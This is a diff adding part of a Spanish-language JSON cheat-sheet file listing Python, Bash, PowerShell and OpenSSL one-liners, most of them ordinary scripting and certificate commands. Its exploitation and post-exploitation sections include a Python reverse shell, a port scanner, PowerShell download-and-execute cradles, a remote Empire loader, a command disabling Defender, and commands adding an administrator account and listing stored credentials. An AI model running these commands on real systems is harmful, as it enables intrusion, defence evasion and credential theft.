+        "name": "Explotacion y Shells",
+        "commands": [
+          {
+            "desc": "Mejorar shell TTY",
+            "cmd": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'"
+          },
+          {
+            "desc": "Shell TTY completa",
+            "cmd": "python3 -c 'import pty,os; pty.spawn(\"/bin/bash\"); os.system(\"stty raw -echo; stty sane\")'"
+          },
+          {
+            "desc": "Reverse shell Python",
+            "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"<IP>\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'"
+          },
+          {
+            "desc": "HTTP request simple",
+            "cmd": "python3 -c 'import requests; print(requests.get(\"http://target.com\").text)'"
+          },
+          {
+            "desc": "POST request",
+            "cmd": "python3 -c 'import requests; print(requests.post(\"http://target.com/login\",data={\"user\":\"admin\",\"pass\":\"123'}).text)'"
+          },
+          {
+            "desc": "Base64 decode",
+            "cmd": "python3 -c 'import base64; print(base64.b64decode(\"SGVsbG8=\").decode())'"
+          },
+          {
+            "desc": "Hash MD5",
+            "cmd": "python3 -c 'import hashlib; print(hashlib.md5(b\"text\").hexdigest())'"
+          },
+          {
+            "desc": "Hash SHA256",
+            "cmd": "python3 -c 'import hashlib; print(hashlib.sha256(b\"text\").hexdigest())'"
+          }
+        ]
+      },
+      {
+        "name": "Procesamiento de Datos",
+        "commands": [
+          {
+            "desc": "Leer JSON",
+            "cmd": "python3 -c 'import json; data=json.load(open(\"file.json\")); print(data)'"
+          },
+          {
+            "desc": "Leer CSV",
+            "cmd": "python3 -c 'import csv; r=csv.reader(open(\"file.csv\")); [print(row) for row in r]'"
+          },
+          {
+            "desc": "Convertir JSON a CSV",
+            "cmd": "python3 -c 'import json,csv; d=json.load(open(\"in.json\")); print(d)'"
+          },
+          {
+            "desc": "Ordenar JSON por key",
+            "cmd": "python3 -c 'import json; d=json.load(open(\"f.json\")); print(json.dumps(d,indent=2,sort_keys=True))'"
+          }
+        ]
+      },
+      {
+        "name": "Regex y Texto",
+        "commands": [
+          {
+            "desc": "Buscar patron en texto",
+            "cmd": "python3 -c 'import re; print(re.findall(r\"\\d+\", \"abc123def456\"))'"
+          },
+          {
+            "desc": "Extraer IPs de texto",
+            "cmd": "python3 -c 'import re; print(re.findall(r\"\\b\\d{1,3}\\.\\d{1,3}\\.\\d{1,3}\\.\\d{1,3}\\b\", open(\"log\").read()))'"
+          },
+          {
+            "desc": "Extraer emails",
+            "cmd": "python3 -c 'import re; print(re.findall(r\"[\\w.+-]+@[\\w-]+\\.[\\w.-]+\", open(\"file\").read()))'"
+          },
+          {
+            "desc": "Extraer URLs",
+            "cmd": "python3 -c 'import re; print(re.findall(r\"https?://[^\\s]+\", open(\"file\").read()))'"
+          }
+        ]
+      },
+      {
+        "name": "File System y OS",
+        "commands": [
+          {
+            "desc": "Listar archivos",
+            "cmd": "python3 -c 'import os; [print(f) for f in os.listdir(\".\")]'"
+          },
+          {
+            "desc": "Recorrer directorios recursivo",
+            "cmd": "python3 -c 'import os; [print(os.path.join(r,f)) for r,_,fs in os.walk(\".\") for f in fs]'"
+          },
+          {
+            "desc": "Verificar si archivo existe",
+            "cmd": "python3 -c 'import os; print(os.path.exists(\"file.txt\"))'"
+          }
+        ]
+      },
+      {
+        "name": "Explotacion Avanzada",
+        "commands": [
+          {
+            "desc": "Escaneo de puertos",
+            "cmd": "python3 -c 'import socket; [print(p) for p in range(1,1024) if socket.socket().connect_ex((\"target.com\",p))==0]'"
+          },
+          {
+            "desc": "Payload encoder",
+            "cmd": "python3 -c 'import base64; print(base64.b64encode(b\"payload\").decode())'"
+          }
+        ]
+      }
+    ]
+  },
+  "bash": {
+    "title": "Bash Cheat Sheet",
+    "description": "Scripting y automatizacion: variables, arrays, condicionales, bucles, manipulacion de texto, pipes y procesos.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><polyline points=\"4 17 10 11 4 5\"/><line x1=\"12\" y1=\"19\" x2=\"20\" y2=\"19\"/></svg>",
+    "sections": [
+      {
+        "name": "Variables y Operadores",
+        "commands": [
+          {
+            "desc": "Asignar variable",
+            "cmd": "VARIABLE=\"valor\""
+          },
+          {
+            "desc": "Usar variable",
+            "cmd": "echo $VARIABLE"
+          },
+          {
+            "desc": "Variable solo lectura",
+            "cmd": "readonly VOR=\"valor\""
+          },
+          {
+            "desc": "Variables de entorno",
+            "cmd": "export PATH=$PATH:/nueva/ruta"
+          },
+          {
+            "desc": "Longitud de string",
+            "cmd": "${#VARIABLE}"
+          },
+          {
+            "desc": "Substring",
+            "cmd": "${VARIABLE:0:5}"
+          },
+          {
+            "desc": "Reemplazo de string",
+            "cmd": "${VARIABLE/viejo/nuevo}"
+          },
+          {
+            "desc": "Valor por defecto",
+            "cmd": "${VAR:-default}"
+          },
+          {
+            "desc": "Comparacion numerica",
+            "cmd": "[ $a -eq $b ]  (-ne -lt -le -gt -ge)"
+          },
+          {
+            "desc": "Comparacion string",
+            "cmd": "[ \"$a\" = \"$b\" ]  (!= -z vacio -n no vacio)"
+          },
+          {
+            "desc": "And logico",
+            "cmd": "[ cond1 ] && [ cond2 ]"
+          },
+          {
+            "desc": "Or logico",
+            "cmd": "[ cond1 ] || [ cond2 ]"
+          }
+        ]
+      },
+      {
+        "name": "Arrays",
+        "commands": [
+          {
+            "desc": "Array indexado",
+            "cmd": "arr=(uno dos tres)"
+          },
+          {
+            "desc": "Acceder elemento",
+            "cmd": "${arr[0]}"
+          },
+          {
+            "desc": "Todos los elementos",
+            "cmd": "${arr[@]}"
+          },
+          {
+            "desc": "Longitud del array",
+            "cmd": "${#arr[@]}"
+          },
+          {
+            "desc": "Agregar elemento",
+            "cmd": "arr+=(cuatro)"
+          },
+          {
+            "desc": "Array asociativo",
+            "cmd": "declare -A map; map[key]=value"
+          },
+          {
+            "desc": "Iterar array",
+            "cmd": "for i in \"${arr[@]}\"; do echo $i; done"
+          }
+        ]
+      },
+      {
+        "name": "Condicionales",
+        "commands": [
+          {
+            "desc": "If-else basico",
+            "cmd": "if [ cond ]; then echo \"yes\"; else echo \"no\"; fi"
+          },
+          {
+            "desc": "If con elif",
+            "cmd": "if [ $x -gt 10 ]; then echo \">10\"; elif [ $x -gt 5 ]; then echo \">5\"; fi"
+          },
+          {
+            "desc": "Test de archivo",
+            "cmd": "-f file (file) -d (dir) -e (exists) -r (read) -w (write) -x (exec)"
+          },
+          {
+            "desc": "Case/Switch",
+            "cmd": "case $var in 1) echo one;; 2) echo two;; *) echo other;; esac"
+          },
+          {
+            "desc": "Ternario",
+            "cmd": "[ $a -gt $b ] && echo \"mayor\" || echo \"menor\""
+          }
+        ]
+      },
+      {
+        "name": "Bucles",
+        "commands": [
+          {
+            "desc": "For simple",
+            "cmd": "for i in {1..5}; do echo $i; done"
+          },
+          {
+            "desc": "For con step",
+            "cmd": "for i in {0..20..2}; do echo $i; done"
+          },
+          {
+            "desc": "For C-style",
+            "cmd": "for ((i=0; i<10; i++)); do echo $i; done"
+          },
+          {
+            "desc": "While",
+            "cmd": "while [ $i -lt 5 ]; do echo $i; i=$((i+1)); done"
+          },
+          {
+            "desc": "Until",
+            "cmd": "until [ $i -ge 5 ]; do echo $i; i=$((i+1)); done"
+          },
+          {
+            "desc": "While con read",
+            "cmd": "while IFS= read -r line; do echo $line; done < archivo.txt"
+          },
+          {
+            "desc": "Loop infinito",
+            "cmd": "while true; do echo \"press Ctrl+C\"; sleep 1; done"
+          },
+          {
+            "desc": "Bucle sobre archivos",
+            "cmd": "for f in *.txt; do echo $f; done"
+          }
+        ]
+      },
+      {
+        "name": "Funciones",
+        "commands": [
+          {
+            "desc": "Funcion simple",
+            "cmd": "mi_funcion() { echo \"hola\"; }"
+          },
+          {
+            "desc": "Funcion con parametros",
+            "cmd": "saludar() { echo \"Hola $1 y $2\"; }"
+          },
+          {
+            "desc": "Return value",
+            "cmd": "sumar() { return $(($1+$2)); }"
+          },
+          {
+            "desc": "Output value (mejor)",
+            "cmd": "sumar() { echo $(($1+$2)); }; result=$(sumar 3 5)"
+          },
+          {
+            "desc": "Local variables",
+            "cmd": "mi_funcion() { local tmp=\"temp\"; echo $tmp; }"
+          },
+          {
+            "desc": "Numero de argumentos",
+            "cmd": "$# es el num de args"
+          }
+        ]
+      },
+      {
+        "name": "Pipes y Redireccion",
+        "commands": [
+          {
+            "desc": "Pipe (stdout a stdin)",
+            "cmd": "cmd1 | cmd2"
+          },
+          {
+            "desc": "Redirigir stdout a archivo",
+            "cmd": "cmd > archivo.txt"
+          },
+          {
+            "desc": "Append stdout",
+            "cmd": "cmd >> archivo.txt"
+          },
+          {
+            "desc": "Redirigir stderr",
+            "cmd": "cmd 2> error.txt"
+          },
+          {
+            "desc": "Redirigir stdout y stderr",
+            "cmd": "cmd > out.txt 2>&1"
+          },
+          {
+            "desc": "Redirigir stderr al null",
+            "cmd": "cmd 2>/dev/null"
+          },
+          {
+            "desc": "Here document",
+            "cmd": "cat <<EOF\nlinea1\nlinea2\nEOF"
+          }
+        ]
+      },
+      {
+        "name": "Text Processing",
+        "commands": [
+          {
+            "desc": "Contar palabras/lineas",
+            "cmd": "wc -l archivo"
+          },
+          {
+            "desc": "Ordenar",
+            "cmd": "sort archivo"
+          },
+          {
+            "desc": "Ordenar unicos",
+            "cmd": "sort archivo | uniq"
+          },
+          {
+            "desc": "Contar unicos",
+            "cmd": "sort archivo | uniq -c"
+          },
+          {
+            "desc": "Cut por delimiter",
+            "cmd": "cut -d: -f1,3 /etc/passwd"
+          },
+          {
+            "desc": "Tr - traducir/eliminar",
+            "cmd": "tr 'a-z' 'A-Z' < archivo"
+          },
+          {
+            "desc": "Head - primeras lineas",
+            "cmd": "head -20 archivo"
+          },
+          {
+            "desc": "Tail - ultimas lineas",
+            "cmd": "tail -20 archivo"
+          },
+          {
+            "desc": "Tail en tiempo real",
+            "cmd": "tail -f archivo.log"
+          },
+          {
+            "desc": "Paste - combinar archivos",
+            "cmd": "paste -d, archivo1 archivo2"
+          },
+          {
+            "desc": "Xargs",
+            "cmd": "cat archivos.txt | xargs rm"
+          },
+          {
+            "desc": "Xargs con parallel",
+            "cmd": "cat urls.txt | xargs -P 10 -I {} curl {}"
+          }
+        ]
+      },
+      {
+        "name": "Seguridad y Utilidades",
+        "commands": [
+          {
+            "desc": "Generar contrasena aleatoria",
+            "cmd": "openssl rand -base64 32"
+          },
+          {
+            "desc": "Generar hash SHA256",
+            "cmd": "echo -n \"texto\" | sha256sum"
+          },
+          {
+            "desc": "Generar hash MD5",
+            "cmd": "echo -n \"texto\" | md5sum"
+          },
+          {
+            "desc": "Crear usuario",
+            "cmd": "sudo useradd -m usuario"
+          },
+          {
+            "desc": "Cambiar permisos recursivo",
+            "cmd": "chmod -R 755 /directorio"
+          },
+          {
+            "desc": "Buscar archivos con SUID",
+            "cmd": "find / -perm -4000 -type f 2>/dev/null"
+          },
+          {
+            "desc": "Verificar puertos abiertos",
+            "cmd": "ss -tulnp"
+          },
+          {
+            "desc": "Procesar JSON con jq",
+            "cmd": "cat data.json | jq '.key'"
+          },
+          {
+            "desc": "Curl con retry",
+            "cmd": "curl --retry 3 --retry-delay 5 <url>"
+          },
+          {
+            "desc": "Watch: ejecutar cada N segundos",
+            "cmd": "watch -n 2 \"docker ps\""
+          }
+        ]
+      }
+    ]
+  },
+  "powershell": {
+    "title": "PowerShell Cheat Sheet",
+    "description": "Administracion y descargas en PowerShell: gestiones de Windows, servicios, archivos y post-explotacion.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><polyline points=\"4 17 10 11 4 5\"/><line x1=\"12\" y1=\"19\" x2=\"20\" y2=\"19\"/></svg>",
+    "sections": [
+      {
+        "name": "Descargas y Red",
+        "commands": [
+          {
+            "desc": "Descargar archivo",
+            "cmd": "Invoke-WebRequest -Uri <url> -OutFile file.exe"
+          },
+          {
+            "desc": "Descargar con WebClient",
+            "cmd": "(New-Object Net.WebClient).DownloadFile(\"<url>\",\"file.exe\")"
+          },
+          {
+            "desc": "Descargar y ejecutar (IEX)",
+            "cmd": "IEX(New-Object Net.WebClient).DownloadString(\"<url>\")"
+          },
+          {
+            "desc": "Download cradle",
+            "cmd": "$c=New-Object Net.WebClient;$c.Proxy=[Net.WebRequest]::GetSystemWebProxy();$c.Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;$c.DownloadFile(\"<url>\",\"out.exe\")"
+          },
+          {
+            "desc": "Invoke-RestMethod basico",
+            "cmd": "Invoke-RestMethod -Uri <url>"
+          },
+          {
+            "desc": "POST request",
+            "cmd": "Invoke-RestMethod -Uri <url> -Method POST -Body @{key=\"value\"}"
+          },
+          {
+            "desc": "Ver configuracion de proxy",
+            "cmd": "Get-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\""
+          }
+        ]
+      },
+      {
+        "name": "Procesos y Servicios",
+        "commands": [
+          {
+            "desc": "Listar procesos",
+            "cmd": "Get-Process"
+          },
+          {
+            "desc": "Matar proceso",
+            "cmd": "Stop-Process -Name nombre"
+          },
+          {
+            "desc": "Listar servicios",
+            "cmd": "Get-Service"
+          },
+          {
+            "desc": "Iniciar servicio",
+            "cmd": "Start-Service nombre"
+          },
+          {
+            "desc": "Detener servicio",
+            "cmd": "Stop-Service nombre"
+          },
+          {
+            "desc": "Ver servicios en ejecucion",
+            "cmd": "Get-Service | Where-Object {$_.Status -eq \"Running\"}"
+          },
+          {
+            "desc": "Ver info de proceso",
+            "cmd": "Get-Process nombre | Select-Object Id,ProcessName,Path"
+          }
+        ]
+      },
+      {
+        "name": "Archivos y Directorios",
+        "commands": [
+          {
+            "desc": "Listar archivos",
+            "cmd": "Get-ChildItem"
+          },
+          {
+            "desc": "Listar recursivo",
+            "cmd": "Get-ChildItem -Recurse"
+          },
+          {
+            "desc": "Crear directorio",
+            "cmd": "New-Item -ItemType Directory -Path \"C:\\nueva\""
+          },
+          {
+            "desc": "Eliminar archivo",
+            "cmd": "Remove-Item archivo"
+          },
+          {
+            "desc": "Leer contenido de archivo",
+            "cmd": "Get-Content archivo.txt"
+          },
+          {
+            "desc": "Escribir en archivo",
+            "cmd": "Set-Content archivo.txt \"contenido\""
+          },
+          {
+            "desc": "Buscar archivos por patron",
+            "cmd": "Get-ChildItem -Path C:\\ -Filter \"*.txt\" -Recurse"
+          },
+          {
+            "desc": "Copiar archivo",
+            "cmd": "Copy-Item origen destino"
+          },
+          {
+            "desc": "Mover archivo",
+            "cmd": "Move-Item origen destino"
+          },
+          {
+            "desc": "Renombrar archivo",
+            "cmd": "Rename-Item viejo nuevo"
+          }
+        ]
+      },
+      {
+        "name": "Usuarios y Seguridad",
+        "commands": [
+          {
+            "desc": "Desactivar defender (Admin)",
+            "cmd": "Set-MpPreference -DisableRealtimeMonitoring $true"
+          },
+          {
+            "desc": "Agregar regla de firewall",
+            "cmd": "New-NetFirewallRule -DisplayName \"Allow\" -Direction Inbound -Program \"C:\\app.exe\" -Action Allow"
+          },
+          {
+            "desc": "Ver usuarios del sistema",
+            "cmd": "Get-LocalUser"
+          },
+          {
+            "desc": "Crear usuario",
+            "cmd": "New-LocalUser -Name \"user\" -Password (ConvertTo-SecureString \"pass\" -AsPlainText -Force)"
+          },
+          {
+            "desc": "Agregar usuario a grupo",
+            "cmd": "Add-LocalGroupMember -Group \"Administrators\" -Member \"user\""
+          },
+          {
+            "desc": "Ver credenciales guardadas",
+            "cmd": "cmdkey /list"
+          },
+          {
+            "desc": "Ver hashes (管理员)",
+            "cmd": "Get-SamDatabase -ErrorAction SilentlyContinue"
+          }
+        ]
+      },
+      {
+        "name": "Red y Enumeracion",
+        "commands": [
+          {
+            "desc": "Ver IPs",
+            "cmd": "Get-NetIPAddress"
+          },
+          {
+            "desc": "Ver conexiones activas",
+            "cmd": "Get-NetTCPConnection"
+          },
+          {
+            "desc": "Ver puertos abiertos",
+            "cmd": "Get-NetTCPConnection -State Listen"
+          },
+          {
+            "desc": "DNS query",
+            "cmd": "Resolve-DnsName domain.com"
+          },
+          {
+            "desc": "Ping sweep",
+            "cmd": "1..254 | %{(Test-Connection -ComputerName \"192.168.1.$_\" -Count 1 -Quiet) ? \"192.168.1.$_ up\" : \"\"}"
+          },
+          {
+            "desc": "Info del sistema",
+            "cmd": "Get-ComputerInfo"
+          },
+          {
+            "desc": "Ver hostname",
+            "cmd": "$env:COMPUTERNAME"
+          },
+          {
+            "desc": "Ver dominio",
+            "cmd": "$env:USERDOMAIN"
+          }
+        ]
+      },
+      {
+        "name": "Ejecucion y Post-Explotacion",
+        "commands": [
+          {
+            "desc": "Ejecutar comando",
+            "cmd": "Invoke-Expression \"whoami\""
+          },
+          {
+            "desc": "Alias para IEX",
+            "cmd": "iex \"whoami\""
+          },
+          {
+            "desc": "Ejecutar como otro usuario",
+            "cmd": "Start-Process cmd -Credential (Get-Credential)"
+          },
+          {
+            "desc": "Ver politicas de grupo",
+            "cmd": "gpresult /r"
+          },
+          {
+            "desc": "Ver historial de comandos",
+            "cmd": "Get-Content (Get-PSReadLineOption).HistorySavePath"
+          },
+          {
+            "desc": "PSReadLine history",
+            "cmd": "Get-Content (Get-PSReadLineOption).HistorySavePath"
+          },
+          {
+            "desc": "PowerShell Empire",
+            "cmd": "IEX(New-Object Net.WebClient).DownloadString(\"<url>/ Invoke-Empire.ps1\")"
+          }
+        ]
+      }
+    ]
+  },
+  "openssl": {
+    "title": "OpenSSL Cheat Sheet",
+    "description": "Generacion y gestion de certificados RSA y X509, hashing, encriptacion, CSR y debugging TLS.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><rect x=\"3\" y=\"11\" width=\"18\" height=\"11\" rx=\"2\" ry=\"2\"/><path d=\"M7 11V7a5 5 0 0 1 10 0v4\"/></svg>",
+    "sections": [
+      {
+        "name": "Certificados y Claves",
+        "commands": [
+          {
+            "desc": "Generar llave RSA 2048",
+            "cmd": "openssl genrsa -out key.pem 2048"
+          },
+          {
+            "desc": "Generar llave RSA 4096",
+            "cmd": "openssl genrsa -out key.pem 4096"
+          },
+          {
+            "desc": "Generar llave ECDSA",
+            "cmd": "openssl ecparam -genkey -name prime256v1 -out ec_key.pem"
+          },
+          {
+            "desc": "Crear CSR (Certificate Signing Request)",
+            "cmd": "openssl req -new -key key.pem -out request.csr"
+          },
+          {
+            "desc": "Crear CSR con campos",
+            "cmd": "openssl req -new -key key.pem -out request.csr -subj \"/C=US/ST=State/L=City/O=Org/CN=domain.com\""
+          },
+          {
+            "desc": "Certificado auto-firmado (365 dias)",
+            "cmd": "openssl req -new -x509 -key key.pem -out cert.pem -days 365"
+          },
+          {
+            "desc": "Certificado auto-firmado con info",
+            "cmd": "openssl req -new -x509 -key key.pem -out cert.pem -days 365 -subj \"/CN=localhost\""
+          },
+          {
+            "desc": "Ver info de certificado",
+            "cmd": "openssl x509 -in cert.pem -text -noout"
+          },
+          {
+            "desc": "Verificar certificado",
+            "cmd": "openssl verify -CAfile ca.pem cert.pem"
+          },
+          {
+            "desc": "Generar DH params",
+            "cmd": "openssl dhparam -out dhparam.pem 2048"
+          },
+          {
+            "desc": "Extraer public key de cert",
+            "cmd": "openssl x509 -pubkey -noout -in cert.pem > pubkey.pem"
+          }
+        ]
+      },
+      {
+        "name": "CSR y CA",
+        "commands": [
+          {
+            "desc": "Crear CA propia",
+            "cmd": "openssl req -new -x509 -days 3650 -key ca_key.pem -out ca_cert.pem"
+          },
+          {
+            "desc": "Crear CSR desde cert existente",
+            "cmd": "openssl x509 -x509toreq -in cert.pem -out request.csr -signkey key.pem"
+          },
+          {
+            "desc": "Firmar CSR con CA",
+            "cmd": "openssl x509 -req -in request.csr -CA ca_cert.pem -CAkey ca_key.pem -out signed_cert.pem -days 365"
+          },
+          {
+            "desc": "Verificar cadena de cert",
+            "cmd": "openssl verify -CAfile ca_cert.pem signed_cert.pem"
+          },
+          {
+            "desc": "Revocar certificado",
+            "cmd": "openssl ca -revoke cert.pem -keyfile ca_key.pem -cert ca_cert.pem"
+          }
+        ]
+      },
+      {
+        "name": "Conversion de Formatos",
+        "commands": [
+          {
+            "desc": "PEM a DER",
+            "cmd": "openssl x509 -in cert.pem -outform DER -out cert.der"
+          },
+          {
+            "desc": "DER a PEM",
+            "cmd": "openssl x509 -in cert.der -inform DER -out cert.pem"
+          },
+          {
+            "desc": "PEM a PKCS12",
+            "cmd": "openssl pkcs12 -export -out cert.p12 -inkey key.pem -in cert.pem"
+          },
+          {
+            "desc": "PKCS12 a PEM",
+            "cmd": "openssl pkcs12 -in cert.p12 -out cert.pem -nodes"
+          },
+          {
+            "desc": "PEM a PKCS7",
+            "cmd": "openssl crl2pkcs7 -nocrl -certfile cert.pem -out cert.p7b"
+          },
+          {
+            "desc": "Extraer key de PKCS12",
+            "cmd": "openssl pkcs12 -in cert.p12 -nocerts -out key.pem -nodes"
+          }
+        ]
+      },
+      {
+        "name": "Hashing y Verificacion",
+        "commands": [
+          {
+            "desc": "Hash SHA256 de archivo",
+            "cmd": "openssl dgst -sha256 archivo"
+          },
+          {
+            "desc": "Hash MD5 de archivo",
+            "cmd": "openssl dgst -md5 archivo"
+          },
+          {
+            "desc": "Hash SHA512 de archivo",
+            "cmd": "openssl dgst -sha512 archivo"
+          },
+          {
+            "desc": "HMAC SHA256",
+            "cmd": "openssl dgst -sha256 -hmac \"clave\" archivo"
+          },
+          {
+            "desc": "Generar hash aleatorio",
+            "cmd": "openssl rand -hex 32"
+          },
+          {
+            "desc": "Generar base64 aleatorio",
+            "cmd": "openssl rand -base64 32"
+          },
+          {
+            "desc": "Generar IV aleatorio",
+            "cmd": "openssl rand -hex 16"
+          }
+        ]
+      },
+      {
+        "name": "Encriptacion y Descifrado",
+        "commands": [
+          {
+            "desc": "Cifrar archivo con AES-256",
+            "cmd": "openssl enc -aes-256-cbc -salt -in archivo.txt -out archivo.enc -k \"clave\""
+          },
+          {
+            "desc": "Descifrar archivo",
+            "cmd": "openssl enc -aes-256-cbc -d -in archivo.enc -out archivo.txt -k \"clave\""
+          },
+          {
+            "desc": "Cifrar con RSA",
+            "cmd": "openssl rsautl -encrypt -pubin -inkey pubkey.pem -in archivo.txt -out archivo.enc"
+          },
+          {
+            "desc": "Descifrar con RSA",
+            "cmd": "openssl rsautl -decrypt -inkey key.pem -in archivo.enc -out archivo.txt"
+          },
+          {
+            "desc": "Encriptar mensaje con pass",
+            "cmd": "openssl enc -aes-256-cbc -salt -pbkdf2 -iter 100000 -in msg.txt -out msg.enc"
+          },
+          {
+            "desc": "Descifrar mensaje con pass",
+            "cmd": "openssl enc -aes-256-cbc -d -pbkdf2 -iter 100000 -in msg.enc -out msg.txt"
+          }
+        ]
+      },
+      {
+        "name": "TLS/SSL Debugging",
+        "commands": [
+          {
+            "desc": "Verificar conexion TLS",
+            "cmd": "openssl s_client -connect host:443"
+          },
+          {
+            "desc": "Verificar con SNI",
+            "cmd": "openssl s_client -connect host:443 -servername domain.com"
+          },
+          {
+            "desc": "Ver certificado del servidor",
+            "cmd": "openssl s_client -connect host:443 </dev/null 2>/dev/null | openssl x509 -text"
+          },
+          {
+            "desc": "Verificar protocolo TLS",
+            "cmd": "openssl s_client -connect host:443 -tls1_2"
+          },
+          {
+            "desc": "Verificar cipher suites",
+            "cmd": "openssl ciphers -v"
+          },
+          {
+            "desc": "Listar ciphers disponibles",
+            "cmd": "openssl ciphers -v \"ALL\""
+          },
+          {
+            "desc": "Test SSL Labs",
+            "cmd": "openssl s_client -connect host:443 -status"
+          }
+        ]
+      }
+    ]
+  }
+}
